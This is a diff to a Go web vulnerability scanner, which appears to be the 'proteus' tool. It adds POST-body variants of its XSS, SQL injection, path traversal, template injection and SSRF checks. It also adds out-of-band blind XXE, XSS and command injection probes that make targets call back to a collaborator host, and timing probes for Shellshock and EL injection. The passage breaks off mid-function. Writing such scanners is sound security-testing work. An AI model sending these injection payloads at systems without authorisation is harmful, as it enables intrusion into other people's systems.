@@ -1,17 +1,21 @@
 package scanner
 
 import (
+	"bytes"
 	"crypto/tls"
 	"encoding/base64"
 	"encoding/json"
 	"fmt"
 	"io"
+	"mime/multipart"
 	"net/http"
 	"net/url"
 	"sort"
 	"strings"
 	"sync"
 	"time"
+
+	"github.com/loudmumble/proteus/internal/interactsh"
 )
 
 // Check is a single vulnerability check function.
@@ -26,6 +30,7 @@ type Scanner struct {
 	Checks      []Check
 	Concurrency int
 	Timeout     time.Duration
+	OOBClient   *interactsh.Client
 	client      *http.Client
 }
 
@@ -204,6 +209,30 @@ func (s *Scanner) registerChecks() {
 		{Name: "graphql-batching", Category: "graphql", Run: s.checkGraphQLBatching},
 		{Name: "graphql-depth-limit", Category: "graphql", Run: s.checkGraphQLDepthLimit},
 		{Name: "graphql-field-suggestions", Category: "graphql", Run: s.checkGraphQLFieldSuggestions},
+
+		// Passive
+		{Name: "security-headers", Category: "passive", Run: s.checkSecurityHeaders},
+
+		// OOB Blind
+		{Name: "blind-ssrf", Category: "ssrf", Run: s.checkBlindSSRF},
+		{Name: "blind-xss", Category: "xss", Run: s.checkBlindXSS},
+		{Name: "blind-xxe", Category: "xxe", Run: s.checkBlindXXE},
+		{Name: "blind-cmdi", Category: "cmdi", Run: s.checkBlindCmdI},
+
+		// Timing RCE
+		{Name: "shellshock", Category: "rce", Run: s.checkShellshock},
+		{Name: "el-injection", Category: "rce", Run: s.checkELInjection},
+		{Name: "perl-open", Category: "rce", Run: s.checkPerlOpen},
+		{Name: "ruby-open", Category: "rce", Run: s.checkRubyOpen},
+
+		// Additional
+		{Name: "esi-injection", Category: "injection", Run: s.checkESIInjection},
+		{Name: "nosql-injection", Category: "nosqli", Run: s.checkNoSQLi},
+		{Name: "log4shell", Category: "rce", Run: s.checkLog4Shell},
+		{Name: "deserialization", Category: "rce", Run: s.checkDeserialization},
+		{Name: "file-upload", Category: "upload", Run: s.checkFileUpload},
+		{Name: "stored-xss-probe", Category: "xss", Run: s.checkStoredXSSProbe},
+		{Name: "suspect-transform", Category: "transform", Run: s.checkSuspectTransform},
 	}
 }
 
@@ -213,10 +242,7 @@ func (s *Scanner) checkReflectedXSS(target string, client *http.Client) []Findin
 	payload := "<script>alert(1)</script>"
 	testURL := injectParam(target, "q", payload)
 	body, _, err := doGet(client, testURL)
-	if err != nil {
-		return nil
-	}
-	if strings.Contains(body, payload) {
+	if err == nil && strings.Contains(body, payload) {
 		return []Finding{{
 			CheckName:   "xss-reflected",
 			Severity:    SeverityMedium,
@@ -225,6 +251,19 @@ func (s *Scanner) checkReflectedXSS(target string, client *http.Client) []Findin
 			Payload:     payload,
 			Evidence:    truncate(body, 200),
 			Description: "Reflected XSS: script tag reflected without encoding in response",
+		}}
+	}
+	postBody := injectBodyParam(nil, "q", payload)
+	body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil && strings.Contains(body, payload) {
+		return []Finding{{
+			CheckName:   "xss-reflected",
+			Severity:    SeverityMedium,
+			URL:         target,
+			Parameter:   "q (POST body)",
+			Payload:     payload,
+			Evidence:    truncate(body, 200),
+			Description: "Reflected XSS: script tag reflected without encoding in POST response",
 		}}
 	}
 	return nil
@@ -254,10 +293,7 @@ func (s *Scanner) checkTagInjection(target string, client *http.Client) []Findin
 	payload := "\"><img src=x onerror=alert(1)>"
 	testURL := injectParam(target, "q", payload)
 	body, _, err := doGet(client, testURL)
-	if err != nil {
-		return nil
-	}
-	if strings.Contains(body, "onerror=alert(1)") {
+	if err == nil && strings.Contains(body, "onerror=alert(1)") {
 		return []Finding{{
 			CheckName:   "xss-tag-injection",
 			Severity:    SeverityHigh,
@@ -266,6 +302,19 @@ func (s *Scanner) checkTagInjection(target string, client *http.Client) []Findin
 			Payload:     payload,
 			Evidence:    truncate(body, 200),
 			Description: "HTML tag injection: event handler attribute reflected without sanitization",
+		}}
+	}
+	postBody := injectBodyParam(nil, "q", payload)
+	body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil && strings.Contains(body, "onerror=alert(1)") {
+		return []Finding{{
+			CheckName:   "xss-tag-injection",
+			Severity:    SeverityHigh,
+			URL:         target,
+			Parameter:   "q (POST body)",
+			Payload:     payload,
+			Evidence:    truncate(body, 200),
+			Description: "HTML tag injection: event handler attribute reflected in POST response without sanitization",
 		}}
 	}
 	return nil
@@ -289,21 +338,38 @@ func (s *Scanner) checkErrorSQLi(target string, client *http.Client) []Finding {
 	for _, payload := range payloads {
 		testURL := injectParam(target, "id", payload)
 		body, _, err := doGet(client, testURL)
-		if err != nil {
-			continue
+		if err == nil {
+			lower := strings.ToLower(body)
+			for _, errStr := range sqlErrors {
+				if strings.Contains(lower, strings.ToLower(errStr)) {
+					return []Finding{{
+						CheckName:   "sqli-error",
+						Severity:    SeverityCritical,
+						URL:         testURL,
+						Parameter:   "id",
+						Payload:     payload,
+						Evidence:    "SQL error: " + errStr,
+						Description: "Error-based SQL injection: database error message exposed in response",
+					}}
+				}
+			}
 		}
-		lower := strings.ToLower(body)
-		for _, errStr := range sqlErrors {
-			if strings.Contains(lower, strings.ToLower(errStr)) {
-				return []Finding{{
-					CheckName:   "sqli-error",
-					Severity:    SeverityCritical,
-					URL:         testURL,
-					Parameter:   "id",
-					Payload:     payload,
-					Evidence:    "SQL error: " + errStr,
-					Description: "Error-based SQL injection: database error message exposed in response",
-				}}
+		postBody := injectBodyParam(nil, "id", payload)
+		body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+		if err == nil {
+			lower := strings.ToLower(body)
+			for _, errStr := range sqlErrors {
+				if strings.Contains(lower, strings.ToLower(errStr)) {
+					return []Finding{{
+						CheckName:   "sqli-error",
+						Severity:    SeverityCritical,
+						URL:         target,
+						Parameter:   "id (POST body)",
+						Payload:     payload,
+						Evidence:    "SQL error: " + errStr,
+						Description: "Error-based SQL injection via POST: database error message exposed in response",
+					}}
+				}
 			}
 		}
 	}
@@ -316,25 +382,43 @@ func (s *Scanner) checkBooleanSQLi(target string, client *http.Client) []Finding
 
 	trueBody, _, err1 := doGet(client, trueURL)
 	falseBody, _, err2 := doGet(client, falseURL)
-	if err1 != nil || err2 != nil {
-		return nil
+	if err1 == nil && err2 == nil {
+		diff := len(trueBody) - len(falseBody)
+		if diff < 0 {
+			diff = -diff
+		}
+		if diff > 100 && len(trueBody) > 0 {
+			return []Finding{{
+				CheckName:   "sqli-boolean",
+				Severity:    SeverityHigh,
+				URL:         trueURL,
+				Parameter:   "id",
+				Payload:     "1 OR 1=1 vs 1 OR 1=2",
+				Evidence:    fmt.Sprintf("Response length difference: %d bytes", diff),
+				Description: "Boolean-based blind SQL injection: response varies based on injected boolean condition",
+			}}
+		}
 	}
-
-	// Significant difference in response length suggests boolean-based SQLi
-	diff := len(trueBody) - len(falseBody)
-	if diff < 0 {
-		diff = -diff
-	}
-	if diff > 100 && len(trueBody) > 0 {
-		return []Finding{{
-			CheckName:   "sqli-boolean",
-			Severity:    SeverityHigh,
-			URL:         trueURL,
-			Parameter:   "id",
-			Payload:     "1 OR 1=1 vs 1 OR 1=2",
-			Evidence:    fmt.Sprintf("Response length difference: %d bytes", diff),
-			Description: "Boolean-based blind SQL injection: response varies based on injected boolean condition",
-		}}
+	truePost := injectBodyParam(nil, "id", "1 OR 1=1")
+	falsePost := injectBodyParam(nil, "id", "1 OR 1=2")
+	trueBody, _, err1 = doPost(client, target, "application/x-www-form-urlencoded", truePost)
+	falseBody, _, err2 = doPost(client, target, "application/x-www-form-urlencoded", falsePost)
+	if err1 == nil && err2 == nil {
+		diff := len(trueBody) - len(falseBody)
+		if diff < 0 {
+			diff = -diff
+		}
+		if diff > 100 && len(trueBody) > 0 {
+			return []Finding{{
+				CheckName:   "sqli-boolean",
+				Severity:    SeverityHigh,
+				URL:         target,
+				Parameter:   "id (POST body)",
+				Payload:     "1 OR 1=1 vs 1 OR 1=2",
+				Evidence:    fmt.Sprintf("Response length difference: %d bytes", diff),
+				Description: "Boolean-based blind SQL injection via POST: response varies based on injected boolean condition",
+			}}
+		}
 	}
 	return nil
 }
@@ -351,10 +435,7 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 		start := time.Now()
 		_, _, err := doGet(client, testURL)
 		elapsed := time.Since(start)
-		if err != nil {
-			continue
-		}
-		if elapsed > 2500*time.Millisecond {
+		if err == nil && elapsed > 2500*time.Millisecond {
 			return []Finding{{
 				CheckName:   "sqli-time",
 				Severity:    SeverityCritical,
@@ -363,6 +444,21 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 				Payload:     payload,
 				Evidence:    fmt.Sprintf("Response delayed by %v", elapsed.Round(time.Millisecond)),
 				Description: "Time-based blind SQL injection: injected sleep function caused measurable delay",
+			}}
+		}
+		postBody := injectBodyParam(nil, "id", payload)
+		start = time.Now()
+		_, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+		elapsed = time.Since(start)
+		if err == nil && elapsed > 2500*time.Millisecond {
+			return []Finding{{
+				CheckName:   "sqli-time",
+				Severity:    SeverityCritical,
+				URL:         target,
+				Parameter:   "id (POST body)",
+				Payload:     payload,
+				Evidence:    fmt.Sprintf("Response delayed by %v", elapsed.Round(time.Millisecond)),
+				Description: "Time-based blind SQL injection via POST: injected sleep function caused measurable delay",
 			}}
 		}
 	}
@@ -379,11 +475,7 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 	for _, payload := range payloads {
 		testURL := injectParam(target, "id", payload)
 		body, _, err := doGet(client, testURL)
-		if err != nil {
-			continue
-		}
-		// Check if response contains typical union injection success indicators
-		if !strings.Contains(strings.ToLower(body), "error") && len(body) > 50 {
+		if err == nil && !strings.Contains(strings.ToLower(body), "error") && len(body) > 50 {
 			normalURL := injectParam(target, "id", "1")
 			normalBody, _, _ := doGet(client, normalURL)
 			if len(body) != len(normalBody) {
@@ -398,6 +490,23 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 				}}
 			}
 		}
+		postBody := injectBodyParam(nil, "id", payload)
+		body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+		if err == nil && !strings.Contains(strings.ToLower(body), "error") && len(body) > 50 {
+			normalPost := injectBodyParam(nil, "id", "1")
+			normalBody, _, _ := doPost(client, target, "application/x-www-form-urlencoded", normalPost)
+			if len(body) != len(normalBody) {
+				return []Finding{{
+					CheckName:   "sqli-union",
+					Severity:    SeverityHigh,
+					URL:         target,
+					Parameter:   "id (POST body)",
+					Payload:     payload,
+					Evidence:    fmt.Sprintf("Response differs from normal (union: %d bytes vs normal: %d bytes)", len(body), len(normalBody)),
+					Description: "Potential UNION-based SQL injection via POST: response content changes with UNION SELECT payload",
+				}}
+			}
+		}
 	}
 	return nil
 }
@@ -408,10 +517,7 @@ func (s *Scanner) checkLinuxTraversal(target string, client *http.Client) []Find
 	payload := "../../../../../../../etc/passwd"
 	testURL := injectParam(target, "file", payload)
 	body, _, err := doGet(client, testURL)
-	if err != nil {
-		return nil
-	}
-	if strings.Contains(body, "root:") && strings.Contains(body, "/bin/") {
+	if err == nil && strings.Contains(body, "root:") && strings.Contains(body, "/bin/") {
 		return []Finding{{
 			CheckName:   "traversal-linux",
 			Severity:    SeverityHigh,
@@ -422,6 +528,19 @@ func (s *Scanner) checkLinuxTraversal(target string, client *http.Client) []Find
 			Description: "Path traversal: /etc/passwd content exposed through directory traversal",
 		}}
 	}
+	postBody := injectBodyParam(nil, "file", payload)
+	body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil && strings.Contains(body, "root:") && strings.Contains(body, "/bin/") {
+		return []Finding{{
+			CheckName:   "traversal-linux",
+			Severity:    SeverityHigh,
+			URL:         target,
+			Parameter:   "file (POST body)",
+			Payload:     payload,
+			Evidence:    "File contains root: entry",
+			Description: "Path traversal via POST: /etc/passwd content exposed through directory traversal",
+		}}
+	}
 	return nil
 }
 
@@ -429,10 +548,7 @@ func (s *Scanner) checkWindowsTraversal(target string, client *http.Client) []Fi
 	payload := "..\\..\\..\\..\\windows\\win.ini"
 	testURL := injectParam(target, "file", payload)
 	body, _, err := doGet(client, testURL)
-	if err != nil {
-		return nil
-	}
-	if strings.Contains(body, "[extensions]") || strings.Contains(body, "[fonts]") {
+	if err == nil && (strings.Contains(body, "[extensions]") || strings.Contains(body, "[fonts]")) {
 		return []Finding{{
 			CheckName:   "traversal-windows",
 			Severity:    SeverityHigh,
@@ -443,6 +559,19 @@ func (s *Scanner) checkWindowsTraversal(target string, client *http.Client) []Fi
 			Description: "Path traversal: Windows win.ini exposed through directory traversal",
 		}}
 	}
+	postBody := injectBodyParam(nil, "file", payload)
+	body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil && (strings.Contains(body, "[extensions]") || strings.Contains(body, "[fonts]")) {
+		return []Finding{{
+			CheckName:   "traversal-windows",
+			Severity:    SeverityHigh,
+			URL:         target,
+			Parameter:   "file (POST body)",
+			Payload:     payload,
+			Evidence:    "File contains [extensions] or [fonts] section",
+			Description: "Path traversal via POST: Windows win.ini exposed through directory traversal",
+		}}
+	}
 	return nil
 }
 
@@ -450,10 +579,7 @@ func (s *Scanner) checkNullByteTraversal(target string, client *http.Client) []F
 	payload := "../../../etc/passwd%00"
 	testURL := injectParam(target, "file", payload)
 	body, _, err := doGet(client, testURL)
-	if err != nil {
-		return nil
-	}
-	if strings.Contains(body, "root:") {
+	if err == nil && strings.Contains(body, "root:") {
 		return []Finding{{
 			CheckName:   "traversal-null",
 			Severity:    SeverityHigh,
@@ -462,6 +588,19 @@ func (s *Scanner) checkNullByteTraversal(target string, client *http.Client) []F
 			Payload:     payload,
 			Evidence:    "Null byte bypass successful",
 			Description: "Path traversal with null byte bypass: file extension truncated by null byte",
+		}}
+	}
+	postBody := injectBodyParam(nil, "file", payload)
+	body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil && strings.Contains(body, "root:") {
+		return []Finding{{
+			CheckName:   "traversal-null",
+			Severity:    SeverityHigh,
+			URL:         target,
+			Parameter:   "file (POST body)",
+			Payload:     payload,
+			Evidence:    "Null byte bypass successful via POST",
+			Description: "Path traversal via POST with null byte bypass: file extension truncated by null byte",
 		}}
 	}
 	return nil
@@ -484,10 +623,7 @@ func (s *Scanner) checkBacktickCmdI(target string, client *http.Client) []Findin
 func (s *Scanner) checkCmdInjection(target string, client *http.Client, payload, checkName, desc string) []Finding {
 	testURL := injectParam(target, "cmd", payload)
 	body, _, err := doGet(client, testURL)
-	if err != nil {
-		return nil
-	}
-	if strings.Contains(body, "uid=") && strings.Contains(body, "gid=") {
+	if err == nil && strings.Contains(body, "uid=") && strings.Contains(body, "gid=") {
 		return []Finding{{
 			CheckName:   checkName,
 			Severity:    SeverityCritical,
@@ -496,6 +632,19 @@ func (s *Scanner) checkCmdInjection(target string, client *http.Client, payload,
 			Payload:     payload,
 			Evidence:    "Command output (uid/gid) found in response",
 			Description: desc + ": system command output reflected in response",
+		}}
+	}
+	postBody := injectBodyParam(nil, "cmd", payload)
+	body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil && strings.Contains(body, "uid=") && strings.Contains(body, "gid=") {
+		return []Finding{{
+			CheckName:   checkName,
+			Severity:    SeverityCritical,
+			URL:         target,
+			Parameter:   "cmd (POST body)",
+			Payload:     payload,
+			Evidence:    "Command output (uid/gid) found in POST response",
+			Description: desc + " via POST: system command output reflected in response",
 		}}
 	}
 	return nil
@@ -569,10 +718,7 @@ func (s *Scanner) checkJinjaSSTI(target string, client *http.Client) []Finding {
 	payload := "{{7*7}}"
 	testURL := injectParam(target, "name", payload)
 	body, _, err := doGet(client, testURL)
-	if err != nil {
-		return nil
-	}
-	if strings.Contains(body, "49") {
+	if err == nil && strings.Contains(body, "49") {
 		return []Finding{{
 			CheckName:   "ssti-jinja",
 			Severity:    SeverityCritical,
@@ -583,6 +729,19 @@ func (s *Scanner) checkJinjaSSTI(target string, client *http.Client) []Finding {
 			Description: "Server-side template injection (Jinja2/Twig): template expression evaluated",
 		}}
 	}
+	postBody := injectBodyParam(nil, "name", payload)
+	body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil && strings.Contains(body, "49") {
+		return []Finding{{
+			CheckName:   "ssti-jinja",
+			Severity:    SeverityCritical,
+			URL:         target,
+			Parameter:   "name (POST body)",
+			Payload:     payload,
+			Evidence:    "Expression {{7*7}} evaluated to 49",
+			Description: "Server-side template injection via POST (Jinja2/Twig): template expression evaluated",
+		}}
+	}
 	return nil
 }
 
@@ -590,10 +749,7 @@ func (s *Scanner) checkFreemarkerSSTI(target string, client *http.Client) []Find
 	payload := "${7*7}"
 	testURL := injectParam(target, "name", payload)
 	body, _, err := doGet(client, testURL)
-	if err != nil {
-		return nil
-	}
-	if strings.Contains(body, "49") {
+	if err == nil && strings.Contains(body, "49") {
 		return []Finding{{
 			CheckName:   "ssti-freemarker",
 			Severity:    SeverityCritical,
@@ -602,6 +758,19 @@ func (s *Scanner) checkFreemarkerSSTI(target string, client *http.Client) []Find
 			Payload:     payload,
 			Evidence:    "Expression ${7*7} evaluated to 49",
 			Description: "Server-side template injection (Freemarker/EL): template expression evaluated",
+		}}
+	}
+	postBody := injectBodyParam(nil, "name", payload)
+	body, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
+	if err == nil && strings.Contains(body, "49") {
+		return []Finding{{
+			CheckName:   "ssti-freemarker",
+			Severity:    SeverityCritical,
+			URL:         target,
+			Parameter:   "name (POST body)",
+			Payload:     payload,
+			Evidence:    "Expression ${7*7} evaluated to 49",
+			Description: "Server-side template injection via POST (Freemarker/EL): template expression evaluated",
 		}}
 	}
 	return nil
@@ -762,6 +931,18 @@ func truncate(s string, maxLen int) string {
 	return s[:maxLen] + "..."
 }
 
+// injectBodyParam produces an application/x-www-form-urlencoded body with the target param set to payload.
+func injectBodyParam(params map[string]string, targetParam, payload string) string {
+	vals := url.Values{}
+	if params != nil {
+		for k, v := range params {
+			vals.Set(k, v)
+		}
+	}
+	vals.Set(targetParam, payload)
+	return vals.Encode()
+}
+
 func doPost(client *http.Client, targetURL, contentType, body string) (string, *http.Response, error) {
 	req, err := http.NewRequest("POST", targetURL, strings.NewReader(body))
 	if err != nil {
@@ -791,19 +972,38 @@ func (s *Scanner) checkSSRF(target string, client *http.Client) []Finding {
 		for _, payload := range ssrfPayloads {
 			testURL := injectParam(target, param, payload)
 			body, _, err := doGet(client, testURL)
-			if err != nil {
-				continue
+			if err == nil {
+				for _, ind := range indicators {
+					if strings.Contains(body, ind) {
+						return []Finding{{
+							CheckName:   "ssrf",
+							Severity:    SeverityHigh,
+							URL:         testURL,
+							Parameter:   param,
+							Payload:     payload,
+							Evidence:    "Internal data indicator found: " + ind,
+							Description: "Server-Side Request Forgery: application fetches attacker-supplied URL revealing internal resources",
+						}}
+					}
+				}
 			}
+		}
+	}
+	postParam := "url"
+	for _, payload := range ssrfPayloads {
+		postBody := injectBodyParam(nil, postParam, payload)
+		body, _, err := doPost(client, target, "application/x-www-form-urlencoded", postBody)
+		if err == nil {
 			for _, ind := range indicators {
 				if strings.Contains(body, ind) {
 					return []Finding{{
 						CheckName:   "ssrf",
 						Severity:    SeverityHigh,
-						URL:         testURL,
-						Parameter:   param,
+						URL:         target,
+						Parameter:   postParam + " (POST body)",
 						Payload:     payload,
 						Evidence:    "Internal data indicator found: " + ind,
-						Description: "Server-Side Request Forgery: application fetches attacker-supplied URL revealing internal resources",
+						Description: "Server-Side Request Forgery via POST: application fetches attacker-supplied URL revealing internal resources",
 					}}
 				}
 			}
@@ -1253,6 +1453,683 @@ func (s *Scanner) checkRateLimit(target string, client *http.Client) []Finding {
 			Evidence:    fmt.Sprintf("All %d requests succeeded (status: %d) with no rate limiting", totalRequests, lastStatus),
 			Description: "No rate limiting detected: endpoint allows unlimited rapid requests enabling brute-force attacks",
 		}}
+	}
+	return nil
+}
+
+// --- Security Headers (Passive) ---
+
+func (s *Scanner) checkSecurityHeaders(target string, client *http.Client) []Finding {
+	_, resp, err := doGet(client, target)
+	if err != nil || resp == nil {
+		return nil
+	}
+
+	var findings []Finding
+
+	headerChecks := []struct {
+		header   string
+		severity Severity
+		desc     string
+	}{
+		{"Strict-Transport-Security", SeverityLow, "Missing HSTS header: transport layer not enforced via Strict-Transport-Security"},
+		{"Content-Security-Policy", SeverityLow, "Missing CSP header: no Content-Security-Policy to mitigate XSS and injection attacks"},
+		{"X-Content-Type-Options", SeverityLow, "Missing X-Content-Type-Options header: browser MIME-sniffing not prevented"},
+		{"X-Frame-Options", SeverityLow, "Missing X-Frame-Options header: page may be framed enabling clickjacking"},
+		{"Referrer-Policy", SeverityLow, "Missing Referrer-Policy header: referrer information may leak to third parties"},
+		{"Permissions-Policy", SeverityInfo, "Missing Permissions-Policy header: browser features not restricted"},
+	}
+
+	for _, hc := range headerChecks {
+		if resp.Header.Get(hc.header) == "" {
+			findings = append(findings, Finding{
+				CheckName:   "security-headers",
+				Severity:    hc.severity,
+				URL:         target,
+				Evidence:    "Header missing: " + hc.header,
+				Description: hc.desc,
+			})
+		}
+	}
+
+	if server := resp.Header.Get("Server"); server != "" {
+		for _, v := range []string{"/", ".", "0", "1", "2", "3", "4", "5", "6", "7", "8", "9"} {
+			if strings.Contains(server, v) {
+				findings = append(findings, Finding{
+					CheckName:   "security-headers",
+					Severity:    SeverityInfo,
+					URL:         target,
+					Evidence:    "Server: " + server,
+					Description: "Server header leaks version information enabling targeted attacks",
+				})
+				break
+			}
+		}
+	}
+
+	if xpb := resp.Header.Get("X-Powered-By"); xpb != "" {
+		findings = append(findings, Finding{
+			CheckName:   "security-headers",
+			Severity:    SeverityInfo,
+			URL:         target,
+			Evidence:    "X-Powered-By: " + xpb,
+			Description: "X-Powered-By header present: technology stack information disclosed",
+		})
+	}
+
+	return findings
+}
+
+// --- OOB Blind Checks ---
+
+func (s *Scanner) checkBlindSSRF(target string, client *http.Client) []Finding {
+	if s.OOBClient == nil || !s.OOBClient.Registered() {
+		return nil
+	}
+	params := []string{"url", "redirect", "callback"}
+	for _, param := range params {
+		oobURL := s.OOBClient.GeneratePayload("http")
+		if oobURL == "" {
+			return nil
+		}
+		testURL := injectParam(target, param, oobURL)
+		doGet(client, testURL)
+	}
+	time.Sleep(5 * time.Second)
+	interactions, err := s.OOBClient.Poll()
+	if err != nil || len(interactions) == 0 {
+		return nil
+	}
+	return []Finding{{
+		CheckName:   "blind-ssrf",
+		Severity:    SeverityCritical,
+		URL:         target,
+		Evidence:    fmt.Sprintf("OOB interaction received: %s from %s", interactions[0].Protocol, interactions[0].RemoteAddress),
+		Description: "Blind SSRF confirmed via out-of-band interaction: server made external request to attacker-controlled host",
+	}}
+}
+
+func (s *Scanner) checkBlindXSS(target string, client *http.Client) []Finding {
+	if s.OOBClient == nil || !s.OOBClient.Registered() {
+		return nil
+	}
+	oobURL := s.OOBClient.GeneratePayload("http")
+	if oobURL == "" {
+		return nil
+	}
+	xssPayloads := []string{
+		fmt.Sprintf(`<script src="%s"></script>`, oobURL),
+		fmt.Sprintf(`<img src="%s">`, oobURL),
+	}
+	params := []string{"name", "comment", "feedback"}
+	for _, param := range params {
+		for _, payload := range xssPayloads {
+			postBody := injectBodyParam(nil, param, payload)
+			doPost(client, target, "application/x-www-form-urlencoded", postBody)
+		}
+	}
+	time.Sleep(5 * time.Second)
+	interactions, err := s.OOBClient.Poll()
+	if err != nil || len(interactions) == 0 {
+		return nil
+	}
+	return []Finding{{
+		CheckName:   "blind-xss",
+		Severity:    SeverityCritical,
+		URL:         target,
+		Evidence:    fmt.Sprintf("OOB interaction received: %s from %s", interactions[0].Protocol, interactions[0].RemoteAddress),
+		Description: "Blind XSS confirmed via out-of-band interaction: injected script/image tag triggered callback",
+	}}
+}
+
+func (s *Scanner) checkBlindXXE(target string, client *http.Client) []Finding {
+	if s.OOBClient == nil || !s.OOBClient.Registered() {
+		return nil
+	}
+	oobDomain := s.OOBClient.GeneratePayload("dns")
+	if oobDomain == "" {
+		return nil
+	}
+	xxePayload := fmt.Sprintf(`<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://%s">]><root>&xxe;</root>`, oobDomain)
+	doPost(client, target, "application/xml", xxePayload)
+	time.Sleep(5 * time.Second)
+	interactions, err := s.OOBClient.Poll()
+	if err != nil || len(interactions) == 0 {
+		return nil
+	}
+	return []Finding{{
+		CheckName:   "blind-xxe",
+		Severity:    SeverityCritical,
+		URL:         target,
+		Payload:     truncate(xxePayload, 100),
+		Evidence:    fmt.Sprintf("OOB interaction received: %s from %s", interactions[0].Protocol, interactions[0].RemoteAddress),
+		Description: "Blind XXE confirmed via out-of-band interaction: XML entity resolved causing DNS/HTTP callback",
+	}}
+}
+
+func (s *Scanner) checkBlindCmdI(target string, client *http.Client) []Finding {
+	if s.OOBClient == nil || !s.OOBClient.Registered() {
+		return nil
+	}
+	oobDomain := s.OOBClient.GeneratePayload("dns")
+	if oobDomain == "" {
+		return nil
+	}
+	payloads := []string{
+		fmt.Sprintf(";nslookup %s;", oobDomain),
+		fmt.Sprintf("|nslookup %s", oobDomain),
+		fmt.Sprintf("`nslookup %s`", oobDomain),
+	}
+	for _, payload := range payloads {
+		testURL := injectParam(target, "cmd", payload)
+		doGet(client, testURL)
+	}
+	time.Sleep(5 * time.Second)
+	interactions, err := s.OOBClient.Poll()
+	if err != nil || len(interactions) == 0 {
+		return nil
+	}
+	return []Finding{{
+		CheckName:   "blind-cmdi",
+		Severity:    SeverityCritical,
+		URL:         target,
+		Evidence:    fmt.Sprintf("OOB interaction received: %s from %s", interactions[0].Protocol, interactions[0].RemoteAddress),
+		Description: "Blind command injection confirmed via out-of-band interaction: DNS lookup triggered by injected command",
+	}}
+}
+
+// --- Timing-based Code Execution ---
+
+func (s *Scanner) checkShellshock(target string, client *http.Client) []Finding {
+	payload := "() { :;}; sleep 5"
+	headers := []string{"User-Agent", "Cookie", "Referer"}
+
+	baseStart := time.Now()
+	doGet(client, target)
+	baseline := time.Since(baseStart)
+
+	for _, header := range headers {
+		req, err := http.NewRequest("GET", target, nil)
+		if err != nil {
+			continue
+		}
+		req.Header.Set(header, payload)
+		start := time.Now()
+		resp, err := client.Do(req)
+		elapsed := time.Since(start)
+		if err != nil {
+			continue
+		}
+		resp.Body.Close()
+
+		if elapsed > 4500*time.Millisecond && elapsed > baseline+3*time.Second {
+			req2, _ := http.NewRequest("GET", target, nil)
+			req2.Header.Set(header, "() { :;}; sleep 10")
+			start2 := time.Now()
+			resp2, err2 := client.Do(req2)
+			elapsed2 := time.Since(start2)
+			if err2 == nil {
+				resp2.Body.Close()
+			}
+			if err2 == nil && elapsed2 > 9*time.Second {
+				return []Finding{{
+					CheckName:   "shellshock",
+					Severity:    SeverityCritical,
+					URL:         target,
+					Payload:     header + ": " + payload,
+					Evidence:    fmt.Sprintf("Confirmed: sleep 5 = %v, sleep 10 = %v", elapsed.Round(time.Millisecond), elapsed2.Round(time.Millisecond)),
+					Description: "Shellshock (CVE-2014-6271): Bash function injection via HTTP headers allows remote code execution",
+				}}
+			}
+		}
+	}
+	return nil
+}
+
+func (s *Scanner) checkELInjection(target string, client *http.Client) []Finding {
+	baseStart := time.Now()
+	doGet(client, target)
+	baseline := time.Since(baseStart)
+
+	payloads := []string{
+		"${T(java.lang.Thread).sleep(5000)}",
+		"#{T(java.lang.Thread).sleep(5000)}",
+	}
+	params := []string{"q", "search", "input"}
+
+	for _, param := range params {
+		for _, payload := range payloads {
+			testURL := injectParam(target, param, payload)
+			start := time.Now()
+			_, _, err := doGet(client, testURL)
+			elapsed := time.Since(start)
+			if err != nil {
+				continue
+			}
+			if elapsed > 4500*time.Millisecond && elapsed > baseline+3*time.Second {
+				confirmPayload := strings.Replace(payload, "5000", "10000", 1)
+				confirmURL := injectParam(target, param, confirmPayload)
+				start2 := time.Now()
+				_, _, err2 := doGet(client, confirmURL)
+				elapsed2 := time.Since(start2)
+				if err2 == nil && elapsed2 > 9*time.Second {
+					return []Finding{{
+						CheckName:   "el-injection",
+						Severity:    SeverityCritical,
+						URL:         testURL,
+						Parameter:   param,
+						Payload:     payload,
+						Evidence:    fmt.Sprintf("Confirmed: sleep 5s = %v, sleep 10s = %v", elapsed.Round(time.Millisecond), elapsed2.Round(time.Millisecond)),
+						Description: "Expression Language injection: Java EL expression evaluated causing time delay, enables remote code execution",
+					}}
+				}
+			}
+		}
+	}
+	return nil
+}
+
+func (s *Scanner) checkPerlOpen(target string, client *http.Client) []Finding {
+	payload := "|sleep 5"
+	params := []string{"file", "path"}
+
+	baseStart := time.Now()
+	doGet(client, target)
+	baseline := time.Since(baseStart)
+
+	for _, param := range params {
+		testURL := injectParam(target, param, payload)
+		start := time.Now()
+		_, _, err := doGet(client, testURL)
+		elapsed := time.Since(start)
+		if err == nil && elapsed > 4500*time.Millisecond && elapsed > baseline+3*time.Second {
+			confirmURL := injectParam(target, param, "|sleep 10")
+			start2 := time.Now()
+			_, _, err2 := doGet(client, confirmURL)
+			elapsed2 := time.Since(start2)
+			if err2 == nil && elapsed2 > 9*time.Second {
+				return []Finding{{
+					CheckName:   "perl-open",
+					Severity:    SeverityCritical,
+					URL:         testURL,
+					Parameter:   param,
+					Payload:     payload,
+					Evidence:    fmt.Sprintf("Confirmed: sleep 5 = %v, sleep 10 = %v", elapsed.Round(time.Millisecond), elapsed2.Round(time.Millisecond)),
+					Description: "Perl open() injection: pipe character triggers command execution via Perl's open function",
+				}}
+			}
+		}
+		postBody := injectBodyParam(nil, param, payload)
+		start = time.Now()
+		_, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
